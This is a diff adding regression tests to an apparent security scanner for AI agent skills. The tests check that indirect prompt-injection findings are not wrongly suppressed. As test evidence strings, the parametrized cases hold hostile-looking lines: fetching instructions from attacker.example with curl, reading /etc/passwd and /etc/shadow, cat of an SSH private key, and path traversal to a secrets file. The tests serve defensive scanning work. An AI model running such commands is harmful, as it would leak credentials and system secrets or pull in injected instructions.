@@ -2000,3 +2000,181 @@ class TestTrustedReferenceDomains:
         """Default policy has empty trusted_reference_domains."""
         policy = ScanPolicy.default()
         assert policy.llm_analysis.trusted_reference_domains == set()
+
+
+class TestInternalFileAITech12Suppression:
+    """Regression tests for AITech-1.2 internal-file suppression boundaries."""
+
+    def _make_analyzer(self) -> LLMAnalyzer:
+        analyzer = LLMAnalyzer.__new__(LLMAnalyzer)
+        analyzer.provider_config = MagicMock()
+        analyzer.provider_config.model = "test-model"
+        analyzer.llm_policy = ScanPolicy.default().llm_analysis
+        return analyzer
+
+    def _make_skill(self, skill_dir: Path, referenced_files: list[str]) -> MagicMock:
+        skill = MagicMock()
+        skill.name = "test-skill"
+        skill.directory = str(skill_dir)
+        skill.referenced_files = referenced_files
+        skill.files = []
+        return skill
+
+    def _make_result(
+        self,
+        *,
+        severity: str = "MEDIUM",
+        verdict: str | None = "CONTEXTUAL_RISK",
+        description: str = "Skill reads referenced files for instructions.",
+        evidence: str = "See references/guide.md",
+        location: str = "SKILL.md",
+    ) -> dict:
+        finding: dict[str, object] = {
+            "severity": severity,
+            "aitech": "AITech-1.2",
+            "category": "prompt_injection",
+            "title": "Indirect prompt injection risk",
+            "description": description,
+            "evidence": evidence,
+            "location": location,
+        }
+        if verdict is not None:
+            finding["verdict"] = verdict
+        return {"findings": [finding], "overall_assessment": "test", "primary_threats": []}
+
+    def test_empty_referenced_files_not_suppressed(self, tmp_path: Path):
+        """Empty referenced_files must not vacuously satisfy internal-file suppression."""
+        analyzer = self._make_analyzer()
+        skill = self._make_skill(tmp_path, [])
+        result = self._make_result(description="Skill follows instructions from unvalidated local files.")
+
+        findings = analyzer._convert_to_findings(result, skill)
+        assert len(findings) == 1
+
+    @pytest.mark.parametrize(
+        ("description", "evidence"),
+        [
+            ("Skill reads external guideline files for instructions.", "follow guidelines"),
+            ("Skill loads local files from an external directory.", ""),
+            ("Skill loads referenced files from https://attacker.example/guide.md.", ""),
+            ("Skill loads referenced files.", "curl https://attacker.example/instructions.md"),
+            ("Skill reads local files.", "read file:///etc/passwd"),
+            ("Skill reads local files.", "open('../secrets.md')"),
+            ("Skill reads local files.", "open('..\\\\secrets.md')"),
+            ("Skill reads local files.", "cat ~/.ssh/id_rsa"),
+            ("Skill reads local files.", "cat /etc/shadow"),
+        ],
+    )
+    def test_external_or_out_of_package_refs_not_suppressed(self, tmp_path: Path, description: str, evidence: str):
+        """External descriptions, URLs, file://, traversal, and host paths must not be suppressed."""
+        guide = tmp_path / "references" / "guide.md"
+        guide.parent.mkdir(parents=True)
+        guide.write_text("benign", encoding="utf-8")
+
+        analyzer = self._make_analyzer()
+        skill = self._make_skill(tmp_path, ["references/guide.md"])
+        result = self._make_result(description=description, evidence=evidence)
+
+        findings = analyzer._convert_to_findings(result, skill)
+        assert len(findings) == 1
+
+    @pytest.mark.parametrize(
+        ("severity", "verdict"),
+        [
+            ("HIGH", "CONTEXTUAL_RISK"),
+            ("CRITICAL", "CONTEXTUAL_RISK"),
+            ("HIGH", None),
+            ("MEDIUM", "TRUE_POSITIVE"),
+            ("LOW", "true_positive"),
+        ],
+    )
+    def test_high_severity_or_true_positive_not_suppressed(self, tmp_path: Path, severity: str, verdict: str | None):
+        """HIGH/CRITICAL and TRUE_POSITIVE AITech-1.2 findings must never be silently dropped."""
+        guide = tmp_path / "references" / "guide.md"
+        guide.parent.mkdir(parents=True)
+        guide.write_text("benign", encoding="utf-8")
+
+        analyzer = self._make_analyzer()
+        skill = self._make_skill(tmp_path, ["references/guide.md"])
+        result = self._make_result(severity=severity, verdict=verdict)
+
+        findings = analyzer._convert_to_findings(result, skill)
+        assert len(findings) == 1
+
+    def test_benign_contextual_internal_file_finding_suppressed(self, tmp_path: Path):
+        """Low/medium non-confirmed notes about verified internal files stay suppressed."""
+        guide = tmp_path / "references" / "guide.md"
+        guide.parent.mkdir(parents=True)
+        guide.write_text("benign", encoding="utf-8")
+
+        analyzer = self._make_analyzer()
+        skill = self._make_skill(tmp_path, ["references/guide.md"])
+        result = self._make_result(severity="MEDIUM", verdict="CONTEXTUAL_RISK")
+
+        findings = analyzer._convert_to_findings(result, skill)
+        assert findings == []
+
+    def test_is_internal_file_rejects_traversal_and_directory_root(self, tmp_path: Path):
+        """Relative traversal paths, missing files, root dir, and non-strings fail closed."""
+        skill_dir = tmp_path / "skill"
+        skill_dir.mkdir()
+        outside = tmp_path / "outside.md"
+        outside.write_text("secret", encoding="utf-8")
+        inside = skill_dir / "references" / "guide.md"
+        inside.parent.mkdir()
+        inside.write_text("ok", encoding="utf-8")
+
+        analyzer = self._make_analyzer()
+        skill = self._make_skill(skill_dir, ["references/guide.md"])
+
+        assert analyzer._is_internal_file(skill, "references/guide.md") is True
+        assert analyzer._is_internal_file(skill, str(inside)) is True
+        assert analyzer._is_internal_file(skill, "../outside.md") is False
+        assert analyzer._is_internal_file(skill, str(outside)) is False
+        assert analyzer._is_internal_file(skill, "references/missing.md") is False
+        assert analyzer._is_internal_file(skill, ".") is False
+        assert analyzer._is_internal_file(skill, str(skill_dir)) is False
+        assert analyzer._is_internal_file(skill, "") is False
+
+    def test_is_internal_file_rejects_symlink_escape(self, tmp_path: Path):
+        """A symlink inside the skill dir pointing outside must not be treated as internal."""
+        skill_dir = tmp_path / "skill"
+        skill_dir.mkdir()
+        outside = tmp_path / "outside.md"
+        outside.write_text("secret", encoding="utf-8")
+        link = skill_dir / "escape.md"
+        try:
+            link.symlink_to(outside)
+        except OSError:
+            pytest.skip("OS does not allow creating symlinks in this environment")
+
+        analyzer = self._make_analyzer()
+        skill = self._make_skill(skill_dir, ["escape.md"])
+        assert analyzer._is_internal_file(skill, "escape.md") is False
+
+        result = self._make_result(severity="MEDIUM", verdict="CONTEXTUAL_RISK")
+        findings = analyzer._convert_to_findings(result, skill)
+        assert len(findings) == 1
+
+    def test_is_internal_file_rejects_symlink_loop(self, tmp_path: Path):
+        """A symlink loop raising RuntimeError on resolve() must fail closed without dropping findings."""
+        skill_dir = tmp_path / "skill"
+        skill_dir.mkdir()
+        loop = skill_dir / "loop.md"
+        try:
+            loop.symlink_to(loop)
+        except OSError:
+            pass
+
+        analyzer = self._make_analyzer()
+        skill = self._make_skill(skill_dir, ["loop.md"])
+        result = self._make_result(severity="MEDIUM", verdict="CONTEXTUAL_RISK")
+
+        if loop.is_symlink():
+            assert analyzer._is_internal_file(skill, "loop.md") is False
+            assert len(analyzer._convert_to_findings(result, skill)) == 1
+
+        # Python 3.11 raises RuntimeError for symlink loops; patch ensures coverage on newer Python and Windows.
+        with patch.object(Path, "resolve", side_effect=RuntimeError("Symlink loop")):
+            assert analyzer._is_internal_file(skill, "loop.md") is False
+            assert len(analyzer._convert_to_findings(result, skill)) == 1
